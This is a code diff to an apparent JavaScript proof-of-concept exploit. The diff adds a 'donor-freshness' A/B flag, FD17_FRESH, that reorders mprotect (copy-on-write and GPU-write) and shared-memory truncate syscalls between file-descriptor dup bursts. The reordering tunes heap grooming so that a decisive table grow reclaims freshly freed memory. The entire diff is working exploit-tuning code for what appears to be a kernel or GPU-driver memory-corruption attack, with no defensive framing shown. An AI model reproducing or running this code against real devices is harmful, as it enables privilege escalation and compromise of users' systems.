@@ -8,6 +8,12 @@ const P756_ROUNDS = 144;
 // boundary bursts to the MEASURED firstDup, keeping each round's dup total and
 // the 8220 grand total. Set globalThis.FD17_REALIGN=false to force MotoSquid-exact.
 globalThis.FD17_REALIGN = (globalThis.FD17_REALIGN !== false);
+// fd17 donor-freshness A/B (default OFF = current behavior). When ON, the donor
+// free (mprotect-arm + trunc) moves from R9 to between d15a and d15b so the
+// decisive 8192->16384 grow reclaims donors freed ~1 falloc earlier (OURS.bak
+// "staleness ~7" pattern). Dup totals and the 8220 grand total are unchanged.
+// Requires FD17_REALIGN on. Set globalThis.FD17_FRESH=true to enable.
+globalThis.FD17_FRESH = (globalThis.FD17_FRESH === true);
 globalThis.POC_ROUNDS = P756_ROUNDS;
 globalThis.POC_QUIET = false;
 
@@ -692,12 +698,14 @@ function poc_run() {
     const _d9a = _d9aRe ? (96 - q.firstDup) : 82;
     const _d9b = 680 - _d9a; // R9 dup total fixed at 680 (598 at fd14, 601 at fd17)
     calls.push({ raw: p756DupRaw(t, q.zeroFd, _d9a), tag: 'd9a' });
-    calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
-    calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
-    calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
-    calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
-    calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
-    calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+    if (!globalThis.FD17_FRESH) {
+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
+      calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
+      calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+    }
     calls.push({ raw: p756DupRaw(t, q.zeroFd, _d9b), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -720,6 +728,14 @@ function poc_run() {
     const _d15a = _d15aRe ? (112 - q.firstDup) : 98;
     const _d15b = 139 - _d15a; // d15a+d15b fixed at 139 (41 at fd14, 44 at fd17)
     calls.push({ raw: p756DupRaw(t, q.zeroFd, _d15a), tag: 'd15a' });
+    if (globalThis.FD17_FRESH) {
+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
+      calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
+      calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+    }
     calls.push({ raw: p756DupRaw(t, q.zeroFd, _d15b), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
     calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR3'));
